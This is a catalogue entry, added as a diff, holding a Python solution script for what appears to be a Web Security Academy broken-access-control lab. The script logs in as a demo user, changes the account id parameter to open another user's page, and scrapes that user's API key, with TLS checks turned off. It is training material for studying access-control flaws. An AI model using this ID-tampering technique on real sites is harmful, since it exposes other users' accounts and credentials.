@@ -1,0 +1,86 @@
+id: wsa/broken-access-control/lab-07/access_control_lab_07.py
+title: access_control_lab_07.py
+category: Payloads
+tool: null
+vuln_class: Broken Access Control
+tags:
+- wsa
+- broken-access-control
+- python
+source_repo: Web-Security-Academy-Series
+source_path: broken-access-control/lab-07/access_control_lab_07.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/broken-access-control/lab-07/access_control_lab_07.py
+source_license: GPL-3.0-or-later
+upstream_hash: bf31ec0f19614aff0a2b87413f48ca1cc94071b1db2de7954086117dec30b9aa
+ingest_hash: ce9d69b076ee5dd9537c1bebab702fd259c970dd649019d4ef39c81bc6834ca3
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # access_control_lab_07.py
+
+  ```python
+  #!/usr/bin/env python3
+
+  import requests
+  import sys
+  import urllib3
+  from bs4 import BeautifulSoup
+  import re
+
+  urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+  proxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}
+
+  def get_csrf_token(s, url):
+
+      r = s.get(url, verify=False, proxies=proxies)
+      soup = BeautifulSoup(r.text, 'html.parser')
+      csrf = soup.find("input", {'name': 'csrf'})['value']
+      return csrf
+
+
+  def carlos_api_key(s, url):
+
+      # Get CSRF token from login page
+      login_url = url + "/login"
+      csrf_token = get_csrf_token(s, login_url)
+
+      # login as the wiener user
+      print("(+) Logging in as the wiener user...")
+      data_login = {"csrf": csrf_token, "username": "wiener", "password": "peter"}
+
+      r = s.post(login_url, data=data_login, verify=False, proxies=proxies)
+      res = r.text
+      if "Log out" in res:
+          print("(+) Successfully logged in as the wiener user.")
+
+          # Exploit access control vulnerability and access the carlos account
+          carlos_url = url + "/my-account?id=carlos"
+          r = s.get(carlos_url, verify=False, proxies=proxies)
+          res = r.text
+          if "carlos" in res:
+              print("(+) Successfully accessed Carlos's account!")
+              print("(+) Retrieving the API key...")
+              api_key = re.search("Your API Key is:(.*)", res).group(1)
+              print('API key is:' + api_key.split('</div>')[0])
+          else:
+              print("(-) Could not access Carlos's account.")
+              sys.exit(-1)
+      else:
+          print("(-) Could not login as the wiener user.")
+          sys.exit(-1)
+
+  def main():
+      if len(sys.argv) != 2:
+          print("(+) Usage: %s <url" % sys.argv[0])
+          print("(+) Example: %s www.example.com" % sys.argv[0])
+          sys.exit(-1)
+
+      s = requests.Session()
+      url = sys.argv[1]
+      carlos_api_key(s, url)
+
+  if __name__ == "__main__":
+      main()
+  ```
